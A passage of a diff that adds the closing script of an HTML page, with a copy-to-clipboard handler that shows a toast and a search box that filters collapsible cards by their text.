+    navigator.clipboard.writeText(pre.textContent).then(()=>{
+      const toast = document.getElementById('toast');
+      toast.classList.add('show');
+      setTimeout(()=>toast.classList.remove('show'), 1200);
+    });
+  });
+});
+
+document.getElementById('search').addEventListener('input', e=>{
+  const q = e.target.value.toLowerCase().trim();
+  document.querySelectorAll('details.card').forEach(card=>{
+    const text = card.textContent.toLowerCase();
+    if(q === '' || text.includes(q)){
+      card.classList.remove('hidden');
+      if(q !== '') card.open = true;
+    } else {
+      card.classList.add('hidden');
+    }
+  });
+});
+</script>
+</body>
+</html>
